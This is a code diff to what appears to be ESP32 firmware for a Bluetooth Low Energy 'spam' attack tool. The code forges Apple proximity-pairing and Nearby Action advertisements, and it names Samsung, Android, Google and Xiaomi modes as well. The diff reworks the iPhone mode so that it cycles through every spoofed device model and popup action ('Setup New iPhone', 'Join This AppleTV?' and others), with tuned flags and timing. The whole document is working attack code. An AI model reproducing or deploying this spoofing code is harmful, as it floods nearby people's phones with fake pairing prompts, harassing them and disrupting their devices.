@@ -796,10 +796,9 @@ static void publish_payload(const char *name)
     portEXIT_CRITICAL(&s_mux);
 }
 
-static int build_apple_proximity_pair(uint8_t *out, char *name, size_t name_len)
+static int build_apple_proximity_pair_model(const apple_model_t *m,
+                                           uint8_t *out, char *name, size_t name_len)
 {
-    const uint32_t mi = esp_random() % BLE_APPLE_COUNT;
-    const apple_model_t *m = &s_apple_models[mi];
     const uint8_t color = m->colors[esp_random() % m->color_count];
     const uint8_t prefix = (m->device_id == 0x0055 || m->device_id == 0x0030) ? 0x05 : 0x01;
 
@@ -822,6 +821,12 @@ static int build_apple_proximity_pair(uint8_t *out, char *name, size_t name_len)
 
     snprintf(name, name_len, "%s", m->name);
     return 31;
+}
+
+static int build_apple_proximity_pair(uint8_t *out, char *name, size_t name_len)
+{
+    const uint32_t mi = esp_random() % BLE_APPLE_COUNT;
+    return build_apple_proximity_pair_model(&s_apple_models[mi], out, name, name_len);
 }
 
 static int build_nearby_action_packet(uint8_t action, uint8_t flags, const char *label,
@@ -871,17 +876,13 @@ static const apple_action_t s_apple_actions[] = {
 };
 
 static const apple_action_t s_popup_actions[] = {
-    {0x13, "AppleTV AutoFill"},
     {0x24, "Apple Vision Pro"},
-    {0x05, "Apple Watch"},
+    {0x09, "Setup New iPhone"},
+    {0x13, "AppleTV AutoFill"},
     {0x27, "AppleTV Connecting"},
     {0x20, "Join This AppleTV?"},
     {0x19, "AppleTV Audio Sync"},
     {0x1e, "TV Color Balance"},
-    {0x09, "Setup New iPhone"},
-    {0x2f, "Connect to Device"},
-    {0x02, "Transfer Number"},
-    {0x0b, "HomePod Setup"},
     {0x01, "Setup New AppleTV"},
     {0x06, "Pair AppleTV"},
     {0x0d, "HomeKit AppleTV"},
@@ -892,6 +893,17 @@ static int build_action_payload(const apple_action_t *actions, size_t count,
                                 uint8_t *out, char *name, size_t name_len)
 {
     const apple_action_t *a = &actions[esp_random() % count];
+    uint8_t flags = 0xc0;
+    if (a->code == 0x20 && (esp_random() & 1)) {
+        flags = 0xbf;
+    } else if (a->code == 0x09 && (esp_random() & 1)) {
+        flags = 0x40;
+    }
+    return build_nearby_action_packet(a->code, flags, a->label, out, name, name_len);
+}
+
+static int build_action_entry(const apple_action_t *a, uint8_t *out, char *name, size_t name_len)
+{
     uint8_t flags = 0xc0;
     if (a->code == 0x20 && (esp_random() & 1)) {
         flags = 0xbf;
@@ -1010,16 +1022,27 @@ static int build_samsung_easysetup(uint8_t *out, char *name, size_t name_len, ui
     return i;
 }
 
+#define IPHONE_ACTION_COUNT (sizeof(s_popup_actions) / sizeof(s_popup_actions[0]))
+
+static int build_iphone_cycle(uint8_t *out, char *name, size_t name_len)
+{
+    static uint32_t s_iphone_pos;
+    const uint32_t total = (uint32_t)BLE_APPLE_COUNT + (uint32_t)IPHONE_ACTION_COUNT;
+    const uint32_t pos = s_iphone_pos++ % total;
+
+    if (pos < BLE_APPLE_COUNT) {
+        return build_apple_proximity_pair_model(&s_apple_models[pos], out, name, name_len);
+    }
+    return build_action_entry(&s_popup_actions[pos - BLE_APPLE_COUNT], out, name, name_len);
+}
+
 static int build_payload(ble_spam_mode_t mode, uint8_t *out, char *name, size_t name_len)
 {
     if (mode == BLE_MODE_APPLE) {
         return build_apple_payload(out, name, name_len);
     }
     if (mode == BLE_MODE_IPHONE) {
-        if (esp_random() & 1) {
-            return build_apple_proximity_pair(out, name, name_len);
-        }
-        return build_iphone_payload(out, name, name_len);
+        return build_iphone_cycle(out, name, name_len);
     }
     if (mode == BLE_MODE_FUSED) {
         if (esp_random() & 1) {
@@ -1153,9 +1176,9 @@ static void spam_task(void *arg)
         }
 
         uint32_t dwell_ms = BLE_PAYLOAD_MS;
-        if (targeted) {
+        if (targeted || s_mode == BLE_MODE_IPHONE) {
             dwell_ms = 100;
-        } else if (s_mode == BLE_MODE_IPHONE || s_mode == BLE_MODE_APPLE) {
+        } else if (s_mode == BLE_MODE_APPLE) {
             dwell_ms = 50;
         } else if (s_mode == BLE_MODE_ANDROID || s_mode == BLE_MODE_ANDROID_ALL || s_mode == BLE_MODE_GOOGLE || s_mode == BLE_MODE_XIAOMI) {
             dwell_ms = 100;
